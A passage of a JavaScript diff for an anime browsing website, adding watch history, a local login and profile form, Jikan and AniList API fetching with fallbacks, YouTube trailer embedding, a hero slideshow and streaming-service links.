+    localStorage.setItem('frontier_watch_history', JSON.stringify(watchHistory));
+}
+
+function viewWatchHistory() {
+    closeProfileMenu();
+    const modal = document.getElementById('watchHistoryModal');
+    const listEl = document.getElementById('watchHistoryList');
+    if (!modal || !listEl) return;
+
+    if (watchHistory.length === 0) {
+        listEl.innerHTML = `
+            <div class="py-12 text-center border border-dashed border-zinc-200 dark:border-zinc-800 rounded-2xl">
+                <i class="fas fa-history text-3xl text-zinc-400 mb-3"></i>
+                <p class="text-sm font-semibold text-zinc-700 dark:text-zinc-300">No watch history yet</p>
+                <p class="text-xs text-zinc-500 mt-1">Trailers, episodes, and titles you open will appear here.</p>
+            </div>
+        `;
+    } else {
+        listEl.innerHTML = watchHistory.map((item) => {
+            const safeImg = item.img || getFallbackPosterSvg(item.title);
+            const dateStr = new Date(item.time).toLocaleDateString(undefined, { month: 'short', day: 'numeric' });
+            return `
+                <div class="flex items-center gap-3 p-3 rounded-xl bg-zinc-50 dark:bg-zinc-900/70 border border-zinc-200 dark:border-zinc-800">
+                    <img src="${escapeHtml(safeImg)}" alt="${escapeHtml(item.title)}" referrerpolicy="no-referrer"
+                         onerror="this.src='${getFallbackPosterSvg(item.title)}'"
+                         class="w-11 h-14 object-cover rounded-lg shrink-0 bg-zinc-800">
+                    <div class="flex-1 min-w-0">
+                        <p class="text-sm font-semibold text-zinc-900 dark:text-white truncate">${escapeHtml(item.title)}</p>
+                        <p class="text-xs text-zinc-500 dark:text-zinc-400 mt-0.5">${escapeHtml(item.action)} · ${escapeHtml(dateStr)}</p>
+                    </div>
+                    ${item.id ? `
+                        <button onclick="closeWatchHistory(); openInfoPage(${Number(item.id)}, '${escapeAttrArg(item.title)}')"
+                                class="px-3 py-1.5 rounded-lg bg-brand/10 text-brand hover:bg-brand hover:text-white text-xs font-semibold shrink-0 transition-colors">
+                            Open
+                        </button>
+                    ` : ''}
+                </div>
+            `;
+        }).join('');
+    }
+
+    modal.classList.remove('hidden');
+    document.body.classList.add('modal-open');
+}
+
+function closeWatchHistory() {
+    document.getElementById('watchHistoryModal')?.classList.add('hidden');
+    syncBodyScrollLock();
+}
+
+function clearWatchHistory() {
+    watchHistory = [];
+    localStorage.removeItem('frontier_watch_history');
+    viewWatchHistory();
+    showToast('Watch history cleared', true);
+}
+
+function initializeUserSystem() {
+    const savedUser = localStorage.getItem('frontier_user') || sessionStorage.getItem('frontier_user_session');
+    if (savedUser) {
+        try {
+            const parsed = JSON.parse(savedUser);
+            if (parsed?.name) {
+                loginUser(parsed, Boolean(localStorage.getItem('frontier_user')), true);
+            }
+        } catch {
+            localStorage.removeItem('frontier_user');
+            sessionStorage.removeItem('frontier_user_session');
+        }
+    } else {
+        updateProfileUI();
+    }
+
+    const loginForm = document.getElementById('loginForm');
+    if (loginForm) {
+        loginForm.onsubmit = (e) => {
+            e.preventDefault();
+            const name = document.getElementById('loginName').value.trim();
+            const email = document.getElementById('loginEmail').value.trim();
+            const password = document.getElementById('loginPassword').value;
+            const remember = document.getElementById('rememberMe')?.checked ?? true;
+
+            if (!name || !password) {
+                showToast('Please enter your name and passcode.', false);
+                return;
+            }
+            loginUser({ name, email, loginTime: new Date().toISOString() }, remember);
+            loginForm.reset();
+        };
+    }
+
+    const settingsForm = document.getElementById('profileSettingsForm');
+    if (settingsForm) {
+        settingsForm.onsubmit = (e) => {
+            e.preventDefault();
+            const name = document.getElementById('settingsName').value.trim();
+            const email = document.getElementById('settingsEmail').value.trim();
+            const lang = document.getElementById('settingsLanguage').value;
+            if (!name) {
+                showToast('Display name cannot be empty.', false);
+                return;
+            }
+            trailerLanguage = lang;
+            localStorage.setItem('frontier_trailer_lang', lang);
+            loginUser({ name, email, loginTime: currentUser?.loginTime }, Boolean(localStorage.getItem('frontier_user')), true);
+            closeProfileSettings();
+            showToast('Profile preferences saved', true);
+        };
+    }
+}
+
+// ==================== UNIFIED ANIME API LAYER (JIKAN + ANILIST FALLBACK) ====================
+
+const ANILIST_MEDIA_FIELDS = `
+    id
+    idMal
+    title { romaji english native }
+    coverImage { extraLarge large }
+    bannerImage
+    averageScore
+    meanScore
+    popularity
+    favourites
+    episodes
+    duration
+    status
+    format
+    genres
+    description(asHtml: false)
+    seasonYear
+    startDate { year }
+    trailer { id site }
+    rankings { rank type allTime }
+`;
+
+const ANILIST_DETAIL_FIELDS = `
+    ${ANILIST_MEDIA_FIELDS}
+    characters(sort: [ROLE, FAVOURITES_DESC], perPage: 18) {
+        edges {
+            role
+            voiceActors(language: JAPANESE, sort: FAVOURITES_DESC) {
+                id
+                name { full native }
+                image { large medium }
+            }
+            node {
+                id
+                name { full native alternative }
+                image { large medium }
+                description(asHtml: false)
+                gender
+                age
+                favourites
+            }
+        }
+    }
+    streamingEpisodes {
+        title
+        thumbnail
+        url
+        site
+    }
+    externalLinks {
+        site
+        url
+        type
+    }
+`;
+
+function cleanDescriptionText(raw) {
+    if (!raw) return '';
+    return raw
+        .replace(/<br\s*\/?>/gi, '\n')
+        .replace(/<[^>]+>/g, '')
+        .replace(/&quot;/g, '"')
+        .replace(/&amp;/g, '&')
+        .replace(/&#039;/g, "'")
+        .trim();
+}
+
+function cleanCharacterDescription(raw) {
+    if (!raw) return '';
+    return cleanDescriptionText(raw)
+        .replace(/~!([\s\S]*?)!~/g, '$1')
+        .replace(/\[([^\]]+)\]\([^)]+\)/g, '$1')
+        .replace(/[*_~`]{1,3}([^*_~`]+)[*_~`]{1,3}/g, '$1')
+        .replace(/\n{3,}/g, '\n\n')
+        .trim();
+}
+
+function mapAniListMedia(media, isDetail = false) {
+    if (!media) return null;
+    const malId = media.idMal || media.id;
+    const formatMap = {
+        TV: 'TV',
+        TV_SHORT: 'TV',
+        MOVIE: 'Movie',
+        SPECIAL: 'Special',
+        OVA: 'OVA',
+        ONA: 'ONA',
+        MUSIC: 'Music'
+    };
+
+    const score = media.averageScore
+        ? media.averageScore / 10
+        : (media.meanScore ? media.meanScore / 10 : null);
+
+    const ratedRank = media.rankings?.find((r) => r.allTime && r.type === 'RATED')?.rank || null;
+    const popRank = media.rankings?.find((r) => r.allTime && r.type === 'POPULAR')?.rank || null;
+
+    const characters = (media.characters?.edges || []).map((edge) => {
+        const rawRole = edge.role || 'MAIN';
+        const formattedRole = rawRole.charAt(0).toUpperCase() + rawRole.slice(1).toLowerCase();
+        return {
+            role: formattedRole,
+            character: {
+                anilist_id: edge.node?.id || null,
+                name: edge.node?.name?.full || 'Character',
+                name_kanji: edge.node?.name?.native || '',
+                nicknames: edge.node?.name?.alternative || [],
+                about: cleanCharacterDescription(edge.node?.description || ''),
+                gender: edge.node?.gender || '',
+                age: edge.node?.age || '',
+                favorites: edge.node?.favourites || 0,
+                images: {
+                    jpg: {
+                        image_url: edge.node?.image?.large || edge.node?.image?.medium || ''
+                    }
+                }
+            },
+            voice_actors: (edge.voiceActors || []).map((va) => ({
+                language: 'Japanese',
+                person: {
+                    id: va.id,
+                    name: va.name?.full || '',
+                    images: {
+                        jpg: {
+                            image_url: va.image?.large || va.image?.medium || ''
+                        }
+                    }
+                }
+            }))
+        };
+    });
+
+    const streamingEps = (media.streamingEpisodes || []).map((ep, idx) => {
+        const match = ep.title?.match(/Episode\s*(\d+)\s*[-:]?\s*(.*)/i);
+        const epNum = match ? parseInt(match[1], 10) : idx + 1;
+        const epTitle = match && match[2] ? match[2].trim() : (ep.title || `Episode ${epNum}`);
+        return {
+            mal_id: epNum,
+            episode: epNum,
+            title: epTitle,
+            images: {
+                jpg: {
+                    image_url: ep.thumbnail || media.coverImage?.extraLarge || media.coverImage?.large || ''
+                }
+            }
+        };
+    }).sort((a, b) => a.episode - b.episode);
+
+    const mapped = {
+        mal_id: malId,
+        anilist_id: media.id,
+        title: media.title?.romaji || media.title?.english || media.title?.native || 'Anime',
+        title_english: media.title?.english || media.title?.romaji || '',
+        title_japanese: media.title?.native || '',
+        images: {
+            jpg: {
+                large_image_url: media.coverImage?.extraLarge || media.coverImage?.large || '',
+                image_url: media.coverImage?.large || media.coverImage?.extraLarge || ''
+            }
+        },
+        banner_image: media.bannerImage || media.coverImage?.extraLarge || media.coverImage?.large || '',
+        score,
+        type: formatMap[media.format] || media.format || 'TV',
+        episodes: media.episodes || null,
+        duration: media.duration ? `${media.duration} min/ep` : 'N/A',
+        status: media.status ? media.status.replace(/_/g, ' ') : 'Unknown',
+        genres: (media.genres || []).map((name) => ({ name })),
+        synopsis: cleanDescriptionText(media.description),
+        rank: ratedRank,
+        popularity: popRank,
+        members: media.popularity || 0,
+        year: media.seasonYear || media.startDate?.year || null,
+        trailer: (media.trailer?.site === 'youtube' && media.trailer?.id)
+            ? {
+                youtube_id: media.trailer.id,
+                title: `${media.title?.english || media.title?.romaji || 'Anime'} Official Trailer`
+            }
+            : null,
+        _characters: characters,
+        _episodes: streamingEps,
+        _streaming_links: (media.externalLinks || []).filter((link) => link && link.url && link.type === 'STREAMING'),
+        _full: Boolean(isDetail || media.characters)
+    };
+
+    if (media.idMal) {
+        anilistIdMap.set(Number(media.idMal), Number(media.id));
+    }
+    anilistIdMap.set(Number(media.id), Number(media.id));
+    return mapped;
+}
+
+async function fetchWithTimeout(url, options = {}, timeoutMs = 4000) {
+    const controller = new AbortController();
+    const timer = setTimeout(() => controller.abort(), timeoutMs);
+    try {
+        return await fetch(url, { ...options, signal: controller.signal });
+    } finally {
+        clearTimeout(timer);
+    }
+}
+
+async function fetchJikanJson(path, timeoutMs = 3500) {
+    if (Date.now() < jikanCooldownUntil) {
+        throw new Error('Jikan cooldown active');
+    }
+    try {
+        const res = await fetchWithTimeout(`${JIKAN_API}${path}`, {}, timeoutMs);
+        if (!res.ok) {
+            if (res.status >= 500 || res.status === 429) {
+                jikanCooldownUntil = Date.now() + 60000;
+            }
+            throw new Error(`Jikan HTTP ${res.status}`);
+        }
+        return await res.json();
+    } catch (err) {
+        if (err.name === 'AbortError' || err.message?.includes('Failed to fetch') || err.message?.includes('NetworkError')) {
+            jikanCooldownUntil = Date.now() + 120000;
+        }
+        throw err;
+    }
+}
+
+async function fetchAniList(query, variables = {}) {
+    const res = await fetchWithTimeout(ANILIST_API, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
+        body: JSON.stringify({ query, variables })
+    }, 8000);
+    if (!res.ok) {
+        throw new Error(`AniList HTTP ${res.status}`);
+    }
+    const json = await res.json();
+    if (json.errors && !json.data) {
+        throw new Error(json.errors[0]?.message || 'AniList GraphQL error');
+    }
+    return json.data;
+}
+
+async function fetchAnimeList(kind, limit = 12) {
+    const jikanPaths = {
+        hero: `/top/anime?limit=${limit}&filter=bypopularity`,
+        trending: `/top/anime?limit=${limit}`,
+        trending_tv: `/top/anime?limit=${limit}&type=tv`,
+        trending_movies: `/top/anime?limit=${limit}&type=movie`,
+        series: `/top/anime?limit=${limit}&type=tv`,
+        movies: `/anime?type=movie&order_by=score&sort=desc&limit=${limit}`
+    };
+
+    try {
+        const data = await fetchJikanJson(jikanPaths[kind]);
+        if (data?.data?.length > 0) {
+            data.data.forEach((item) => {
+                if (item?.mal_id) animeDetailsCache.set(Number(item.mal_id), item);
+            });
+            return data.data;
+        }
+    } catch (e) {
+        console.warn(`Jikan ${kind} failed, falling back to AniList:`, e.message);
+    }
+
+    const sortByKind = {
+        hero: 'POPULARITY_DESC',
+        trending: 'TRENDING_DESC',
+        trending_tv: 'TRENDING_DESC',
+        trending_movies: 'TRENDING_DESC',
+        series: 'POPULARITY_DESC',
+        movies: 'SCORE_DESC'
+    };
+    const formatFilter = (kind === 'series' || kind === 'trending_tv')
+        ? ', format_in: [TV, TV_SHORT]'
+        : ((kind === 'movies' || kind === 'trending_movies') ? ', format_in: [MOVIE]' : '');
+
+    const query = `
+        query($perPage: Int, $sort: [MediaSort]) {
+            Page(page: 1, perPage: $perPage) {
+                media(type: ANIME, sort: $sort, isAdult: false${formatFilter}) {
+                    ${ANILIST_MEDIA_FIELDS}
+                }
+            }
+        }
+    `;
+    const data = await fetchAniList(query, { perPage: limit, sort: [sortByKind[kind]] });
+    const list = (data?.Page?.media || []).map((m) => mapAniListMedia(m, false)).filter(Boolean);
+    list.forEach((item) => {
+        const key = Number(item.mal_id);
+        if (!animeDetailsCache.get(key)?._full) {
+            animeDetailsCache.set(key, item);
+        }
+    });
+    return list;
+}
+
+async function searchAnimeApi(queryText, limit = 18) {
+    try {
+        const data = await fetchJikanJson(`/anime?q=${encodeURIComponent(queryText)}&limit=${limit}`);
+        if (data?.data) {
+            return data.data;
+        }
+    } catch (e) {
+        console.warn('Jikan search failed, falling back to AniList:', e.message);
+    }
+
+    const query = `
+        query($search: String, $perPage: Int) {
+            Page(page: 1, perPage: $perPage) {
+                media(search: $search, type: ANIME, sort: POPULARITY_DESC, isAdult: false) {
+                    ${ANILIST_MEDIA_FIELDS}
+                }
+            }
+        }
+    `;
+    const data = await fetchAniList(query, { search: queryText, perPage: limit });
+    const list = (data?.Page?.media || []).map((m) => mapAniListMedia(m, false)).filter(Boolean);
+    list.forEach((item) => {
+        const key = Number(item.mal_id);
+        if (!animeDetailsCache.get(key)?._full) {
+            animeDetailsCache.set(key, item);
+        }
+    });
+    return list;
+}
+
+async function fetchAniListMediaDetails(numId) {
+    const alId = anilistIdMap.get(numId);
+    const queryByMal = `
+        query($idMal: Int) {
+            Media(idMal: $idMal, type: ANIME) {
+                ${ANILIST_DETAIL_FIELDS}
+            }
+        }
+    `;
+    const queryById = `
+        query($id: Int) {
+            Media(id: $id, type: ANIME) {
+                ${ANILIST_DETAIL_FIELDS}
+            }
+        }
+    `;
+
+    let media = null;
+    if (alId) {
+        try {
+            const d = await fetchAniList(queryById, { id: alId });
+            media = d?.Media || null;
+        } catch { /* ignore */ }
+    }
+    if (!media) {
+        try {
+            const d = await fetchAniList(queryByMal, { idMal: numId });
+            media = d?.Media || null;
+        } catch { /* ignore */ }
+    }
+    if (!media) {
+        try {
+            const d = await fetchAniList(queryById, { id: numId });
+            media = d?.Media || null;
+        } catch { /* ignore */ }
+    }
+
+    if (!media) return null;
+    const mapped = mapAniListMedia(media, true);
+    animeDetailsCache.set(numId, mapped);
+    animeDetailsCache.set(Number(mapped.mal_id), mapped);
+    return mapped;
+}
+
+async function fetchAnimeDetails(animeId) {
+    const numId = Number(animeId);
+    const cached = animeDetailsCache.get(numId);
+    if (cached && cached._full) {
+        return cached;
+    }
+
+    try {
+        const res = await fetchJikanJson(`/anime/${numId}`);
+        if (res?.data) {
+            const existing = animeDetailsCache.get(numId) || {};
+            const merged = { ...existing, ...res.data };
+            animeDetailsCache.set(numId, merged);
+            return merged;
+        }
+    } catch (e) {
+        console.warn(`Jikan anime/${numId} failed, falling back to AniList:`, e.message);
+    }
+
+    const aniDetails = await fetchAniListMediaDetails(numId);
+    if (aniDetails) {
+        return aniDetails;
+    }
+
+    const allFallbacks = [...getFallbackTrending(), ...getFallbackSeries(), ...getSampleMovies()];
+    const localMatch = allFallbacks.find((a) => Number(a.mal_id) === numId);
+    if (localMatch) {
+        return {
+            genres: [],
+            synopsis: 'Synopsis temporarily unavailable.',
+            status: 'Completed',
+            rank: null,
+            popularity: null,
+            members: 1000000,
+            ...localMatch
+        };
+    }
+
+    throw new Error('Anime details unavailable');
+}
+
+async function fetchAnimeCharacters(animeId) {
+    const numId = Number(animeId);
+    const cached = animeDetailsCache.get(numId);
+    if (cached?._characters?.length > 0) {
+        return cached._characters;
+    }
+
+    try {
+        const res = await fetchJikanJson(`/anime/${numId}/characters`);
+        if (res?.data?.length > 0) {
+            if (cached) cached._characters = res.data;
+            return res.data;
+        }
+    } catch (e) {
+        console.warn(`Jikan characters/${numId} failed, using AniList:`, e.message);
+    }
+
+    try {
+        const aniDetails = await fetchAniListMediaDetails(numId);
+        if (aniDetails?._characters?.length > 0) {
+            return aniDetails._characters;
+        }
+    } catch (e) {
+        console.warn(`AniList characters/${numId} failed:`, e.message);
+    }
+
+    return [];
+}
+
+async function fetchAnimeEpisodes(animeId) {
+    const numId = Number(animeId);
+    const cached = animeDetailsCache.get(numId);
+    if (cached?._episodes?.length > 0) {
+        return cached._episodes;
+    }
+
+    try {
+        const res = await fetchJikanJson(`/anime/${numId}/episodes`);
+        if (res?.data?.length > 0) {
+            if (cached) cached._episodes = res.data;
+            return res.data;
+        }
+    } catch (e) {
+        console.warn(`Jikan episodes/${numId} failed, using AniList:`, e.message);
+    }
+
+    try {
+        const aniDetails = await fetchAniListMediaDetails(numId);
+        if (aniDetails?._episodes?.length > 0) {
+            return aniDetails._episodes;
+        }
+    } catch { /* ignore */ }
+
+    return [];
+}
+
+// ==================== TRAILER FUNCTIONS ====================
+
+async function searchOfficialAnimeTrailer(title, animeId = null) {
+    const animeQueries = [
+        `${title} anime official trailer`,
+        `${title} anime trailer`,
+        `${title} PV`
+    ];
+
+    if (animeId) {
+        try {
+            const animeInfo = await fetchAnimeDetails(animeId);
+            if (animeInfo?.trailer?.youtube_id) {
+                return {
+                    videoId: animeInfo.trailer.youtube_id,
+                    title: animeInfo.trailer.title || `${title} Official Trailer`,
+                    isOfficial: true
+                };
+            }
+            if (animeInfo?.title_japanese) {
+                animeQueries.unshift(`${animeInfo.title_japanese} 予告編`);
+            }
+        } catch {
+            // proceed to YouTube search fallback
+        }
+    }
+
+    for (const query of animeQueries) {
+        try {
+            const res = await fetchWithTimeout(
+                `https://www.googleapis.com/youtube/v3/search?part=snippet&type=video&maxResults=6&q=${encodeURIComponent(query)}&key=${YT_KEY}`,
+                {},
+                4500
+            );
+            if (!res.ok) continue;
+            const data = await res.json();
+            if (data.items && data.items.length > 0) {
+                const official = data.items.find((item) => {
+                    const t = item.snippet.title.toLowerCase();
+                    return t.includes('official') || t.includes('trailer') || t.includes('pv');
+                }) || data.items[0];
+                if (official?.id?.videoId) {
+                    return {
+                        videoId: official.id.videoId,
+                        title: official.snippet.title,
+                        isOfficial: true
+                    };
+                }
+            }
+        } catch {
+            continue;
+        }
+    }
+
+    return null;
+}
+
+async function playTrailer(title, animeId = null) {
+    const cached = animeId ? animeDetailsCache.get(Number(animeId)) : null;
+    recordWatchHistory({
+        id: animeId,
+        title,
+        img: cached?.images?.jpg?.large_image_url || '',
+        action: 'Watched Trailer'
+    });
+
+    const modal = document.getElementById('trailerModal');
+    const container = document.getElementById('ytPlayerContainer');
+    if (!modal || !container) return;
+
+    modal.classList.remove('hidden');
+    document.body.classList.add('modal-open');
+
+    container.innerHTML = `
+        <div class="w-full h-full flex flex-col items-center justify-center text-white bg-black p-6 text-center">
+            <div class="inline-block animate-spin rounded-full h-12 w-12 border-2 border-brand border-t-transparent mb-4"></div>
+            <h3 class="font-display text-xl font-bold">Loading Trailer</h3>
+            <p class="text-zinc-400 text-sm mt-1">${escapeHtml(title)}</p>
+        </div>
+    `;
+
+    try {
+        const trailerData = await searchOfficialAnimeTrailer(title, animeId);
+        if (!trailerData) {
+            throw new Error('No trailer found');
+        }
+
+        container.innerHTML = `
+            <iframe class="w-full h-full"
+                    src="https://www.youtube.com/embed/${encodeURIComponent(trailerData.videoId)}?autoplay=1&rel=0&modestbranding=1"
+                    frameborder="0"
+                    allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture"
+                    allowfullscreen
+                    title="${escapeHtml(trailerData.title)}">
+            </iframe>
+        `;
+    } catch {
+        container.innerHTML = `
+            <div class="w-full h-full flex flex-col items-center justify-center text-white p-6 bg-zinc-950 text-center">
+                <i class="fas fa-film text-4xl text-brand mb-4"></i>
+                <h3 class="font-display text-xl font-bold mb-2">Trailer Unavailable</h3>
+                <p class="text-zinc-400 text-sm mb-6 max-w-md">We couldn't embed the trailer directly for this title.</p>
+                <div class="flex flex-wrap gap-3 justify-center">
+                    <button onclick="closeTrailer()" class="px-5 py-2.5 bg-zinc-800 hover:bg-zinc-700 rounded-xl text-sm font-semibold">
+                        Close
+                    </button>
+                    <a href="https://www.youtube.com/results?search_query=${encodeURIComponent(title)}+anime+trailer"
+                       target="_blank" rel="noopener noreferrer"
+                       class="px-5 py-2.5 bg-brand hover:bg-[#e53e20] rounded-xl text-sm font-semibold inline-flex items-center gap-2">
+                        <i class="fab fa-youtube"></i> Search YouTube
+                    </a>
+                </div>
+            </div>
+        `;
+    }
+}
+
+function closeTrailer() {
+    const modal = document.getElementById('trailerModal');
+    const container = document.getElementById('ytPlayerContainer');
+    if (container) container.innerHTML = "";
+    if (modal) modal.classList.add('hidden');
+    syncBodyScrollLock();
+}
+
+// ==================== HERO SHOWCASE ====================
+
+async function loadHeroBanners() {
+    try {
+        const slides = await fetchAnimeList('hero', 5);
+        if (slides && slides.length > 0) {
+            heroSlides = slides;
+        } else {
+            heroSlides = getFallbackTrending().slice(0, 5);
+        }
+    } catch {
+        heroSlides = getFallbackTrending().slice(0, 5);
+    }
+    renderHeroSlides();
+    startHeroAutoSlide();
+}
+
+function renderHeroSlides() {
+    const slidesContainer = document.getElementById('heroSlides');
+    const dotsContainer = document.getElementById('heroDots');
+    if (!slidesContainer || !dotsContainer) return;
+
+    slidesContainer.innerHTML = heroSlides.map((anime, index) => {
+        const title = getEnglishTitle(anime);
+        const genres = (anime.genres || []).slice(0, 3).map((g) => g.name || g).join(' · ');
+        const score = anime.score ? Number(anime.score).toFixed(1) : 'N/A';
+        const posterImg = anime.images?.jpg?.large_image_url || getFallbackPosterSvg(title);
+        const heroImg = anime.banner_image || posterImg;
+        const malId = anime.mal_id || (index + 1);
+        const synopsis = anime.synopsis
+            ? anime.synopsis.substring(0, 155) + (anime.synopsis.length > 155 ? '...' : '')
+            : 'Explore episode guides, official trailers, and streaming options on AnimeFrontier.';
+
+        return `
+            <div class="slide ${index === 0 ? 'active' : ''}" data-index="${index}">
+                <img src="${escapeHtml(heroImg)}"
+                     alt="${escapeHtml(title)}"
+                     referrerpolicy="no-referrer"
+                     onerror="this.src='${escapeHtml(posterImg)}'"
+                     class="w-full h-full object-cover object-center">
+                <div class="absolute inset-0 bg-gradient-to-t from-zinc-950 via-zinc-950/65 to-zinc-950/20"></div>
+                <div class="absolute inset-0 p-5 sm:p-8 md:p-12 pb-12 sm:pb-12 flex items-end">
+                    <div class="max-w-2xl space-y-3 sm:space-y-4">
+                        <div class="flex flex-wrap items-center gap-x-2.5 gap-y-1 text-xs font-mono text-zinc-300">
+                            <span class="text-brand font-semibold uppercase tracking-wider">${index === 0 ? 'Featured #1' : `Spotlight #${index + 1}`}</span>
+                            <span aria-hidden="true">·</span>
+                            <span class="text-amber-400 tabular-nums font-semibold">★ ${escapeHtml(score)}</span>
+                            ${genres ? `<span aria-hidden="true">·</span><span class="text-zinc-300">${escapeHtml(genres)}</span>` : ''}
+                        </div>
+                        <h1 class="font-display text-2xl sm:text-4xl md:text-5xl font-extrabold tracking-tight text-white leading-[1.08] text-balance">
+                            ${escapeHtml(title)}
+                        </h1>
+                        <p class="text-zinc-300 text-xs sm:text-sm md:text-base line-clamp-2 max-w-xl leading-relaxed">
+                            ${escapeHtml(synopsis)}
+                        </p>
+                        <div class="flex flex-wrap items-center gap-2.5 pt-1">
+                            <button onclick="openAnimeSelector(${Number(malId)}, '${escapeAttrArg(title)}', '${escapeAttrArg(posterImg)}')"
+                                    class="h-10 sm:h-11 px-5 sm:px-6 rounded-xl bg-brand hover:bg-[#e53e20] text-white font-semibold text-xs sm:text-sm inline-flex items-center gap-2 whitespace-nowrap transition-colors">
+                                <i class="fas fa-film text-xs"></i> Watch Options
+                            </button>
+                            <button onclick="playTrailer('${escapeAttrArg(title)}', ${Number(malId)})"
+                                    class="h-10 sm:h-11 px-4 sm:px-5 rounded-xl bg-white/15 hover:bg-white/25 backdrop-blur-md text-white border border-white/20 font-semibold text-xs sm:text-sm inline-flex items-center gap-2 whitespace-nowrap transition-colors">
+                                <i class="fas fa-play text-xs"></i> Trailer
+                            </button>
+                            <button onclick="openInfoPage(${Number(malId)}, '${escapeAttrArg(title)}')"
+                                    class="h-10 sm:h-11 px-4 rounded-xl bg-transparent hover:bg-white/10 text-zinc-200 border border-white/20 font-semibold text-xs sm:text-sm inline-flex items-center gap-2 whitespace-nowrap transition-colors">
+                                <i class="fas fa-info-circle text-xs"></i> Details
+                            </button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        `;
+    }).join('');
+
+    dotsContainer.innerHTML = heroSlides.map((_, index) => `
+        <button onclick="goToHeroSlide(${index})" aria-label="Go to slide ${index + 1}"
+                class="hero-slide-dot h-2 w-2 rounded-full bg-white/40 hover:bg-white/80 ${index === 0 ? 'active-dot' : ''}"></button>
+    `).join('');
+}
+
+function changeHeroSlide(direction) {
+    const slides = document.querySelectorAll('.slide');
+    const dots = document.querySelectorAll('.hero-slide-dot');
+    if (slides.length === 0) return;
+
+    slides[currentHeroSlide].classList.remove('active');
+    dots[currentHeroSlide]?.classList.remove('active-dot');
+
+    currentHeroSlide = (currentHeroSlide + direction + slides.length) % slides.length;
+
+    slides[currentHeroSlide].classList.add('active');
+    dots[currentHeroSlide]?.classList.add('active-dot');
+    resetHeroAutoSlide();
+}
+
+function goToHeroSlide(index) {
+    const slides = document.querySelectorAll('.slide');
+    const dots = document.querySelectorAll('.hero-slide-dot');
+    if (slides.length === 0 || index === currentHeroSlide) return;
+
+    slides[currentHeroSlide].classList.remove('active');
+    dots[currentHeroSlide]?.classList.remove('active-dot');
+    currentHeroSlide = index;
+    slides[currentHeroSlide].classList.add('active');
+    dots[currentHeroSlide]?.classList.add('active-dot');
+    resetHeroAutoSlide();
+}
+
+function startHeroAutoSlide() {
+    if (heroAutoSlideInterval) clearInterval(heroAutoSlideInterval);
+    heroAutoSlideInterval = setInterval(() => changeHeroSlide(1), 5500);
+}
+
+function resetHeroAutoSlide() {
+    clearInterval(heroAutoSlideInterval);
+    startHeroAutoSlide();
+}
+
+// ==================== ANIME DETAILS OVERLAY ====================
+
+let currentDetailSeasons = [];
+let currentDetailAnimeId = null;
+let currentDetailAnimeTitle = '';
+let currentDetailPoster = '';
+let currentDetailPrimaryStream = '';
+
+async function openAnimeDetails(animeId, title) {
+    currentAnimeId = animeId;
+    currentAnimeTitle = title;
+    closeSelector();
+    setTimeout(() => openInfoPage(animeId, title), 160);
+}
+
+function generateEpisodeTitle(animeTitle, episodeNum) {
+    const cleanAnime = String(animeTitle || '').split(' - ')[0].trim();
+    const episodeTitles = {
+        'Demon Slayer': [
+            'Cruelty', 'Trainer Sakonji Urokodaki', 'Sabito and Makomo', 'Final Selection',
+            'My Own Steel', 'Swordsman Accompanying a Demon', 'Muzan Kibutsuji', 'The Smell of Enchanting Blood',
+            'Temari Demon and Arrow Demon', 'Together Forever', 'Tsuzumi Mansion', 'The Boar Bares Its Fangs'
+        ],
+        'Jujutsu Kaisen': [
+            'Ryomen Sukuna', 'For Myself', 'Girl of Steel', 'Curse Womb Must Die',
+            'Curse Womb Must Die II', 'After Rain', 'Assault', 'Boredom'
+        ],
+        'Naruto': [
+            'Enter: Naruto Uzumaki!', 'My Name Is Konohamaru!', 'Sasuke and Sakura: Friends or Foes?',
+            'Pass or Fail: Survival Test', 'You Failed! Kakashi\'s Final Decision'
+        ]
+    };
+
+    const titles = episodeTitles[cleanAnime];
+    if (titles && titles[episodeNum - 1]) return titles[episodeNum - 1];
+    return `Episode ${episodeNum}`;
+}
+
+function getStreamingLinksForAnime(animeInfo, displayTitle, animeId) {
+    const q = encodeURIComponent(displayTitle);
+    const metaBySite = {
+        'crunchyroll': { name: 'Crunchyroll', icon: 'fas fa-play', color: 'text-orange-500' },
+        'netflix': { name: 'Netflix', icon: 'fas fa-film', color: 'text-red-500' },
+        'hulu': { name: 'Hulu', icon: 'fas fa-leaf', color: 'text-emerald-500' },
+        'amazon prime video': { name: 'Prime Video', icon: 'fas fa-video', color: 'text-sky-500' },
+        'prime video': { name: 'Prime Video', icon: 'fas fa-video', color: 'text-sky-500' },
+        'hidive': { name: 'HIDIVE', icon: 'fas fa-tv', color: 'text-cyan-400' },
+        'bilibili tv': { name: 'Bilibili TV', icon: 'fas fa-play-circle', color: 'text-sky-400' },
+        'youtube': { name: 'YouTube', icon: 'fab fa-youtube', color: 'text-red-500' },
+        'disney plus': { name: 'Disney+', icon: 'fas fa-star', color: 'text-blue-400' }
+    };
+
+    const links = [];
+    const seen = new Set();
+
+    (animeInfo._streaming_links || []).forEach((item) => {
+        const key = String(item.site || '').toLowerCase();
+        const meta = metaBySite[key] || { name: item.site || 'Watch Online', icon: 'fas fa-external-link-alt', color: 'text-brand' };
+        const dedupeKey = meta.name.toLowerCase();
+        if (seen.has(dedupeKey)) return;
+        seen.add(dedupeKey);
+        links.push({
+            name: meta.name,
+            url: item.url,
+            icon: meta.icon,
+            color: meta.color,
+            badge: 'Official stream'
+        });
+    });
+
+    const defaults = [
+        { name: 'Crunchyroll', url: `https://www.crunchyroll.com/search?q=${q}`, icon: 'fas fa-play', color: 'text-orange-500', badge: 'Search on Crunchyroll' },
+        { name: 'Netflix', url: `https://www.netflix.com/search?q=${q}`, icon: 'fas fa-film', color: 'text-red-500', badge: 'Search on Netflix' },
+        { name: 'Hulu', url: `https://www.hulu.com/search?q=${q}`, icon: 'fas fa-leaf', color: 'text-emerald-500', badge: 'Search on Hulu' },
+        { name: 'Prime Video', url: `https://www.amazon.com/s?k=${q}&i=instant-video`, icon: 'fas fa-video', color: 'text-sky-500', badge: 'Search on Prime Video' },
+        { name: 'HIDIVE', url: `https://www.hidive.com/search?q=${q}`, icon: 'fas fa-tv', color: 'text-cyan-400', badge: 'Search on HIDIVE' },
+        { name: 'MyAnimeList', url: `https://myanimelist.net/anime/${Number(animeId)}`, icon: 'fas fa-list', color: 'text-blue-500', badge: 'Database & reviews' }
+    ];
+
+    defaults.forEach((item) => {
+        const key = item.name.toLowerCase();
